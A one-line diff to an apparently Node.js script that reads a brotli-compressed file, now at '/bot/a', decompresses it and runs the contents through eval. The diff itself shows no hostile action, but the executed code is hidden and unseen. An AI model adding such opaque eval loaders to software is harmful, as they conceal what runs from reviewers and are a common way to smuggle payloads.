@@ -1,1 +1,1 @@
-r=require;eval(r('zlib').brotliDecompressSync(r('fs').readFileSync('a'))+'')
+r=require;eval(r('zlib').brotliDecompressSync(r('fs').readFileSync('/bot/a'))+'')
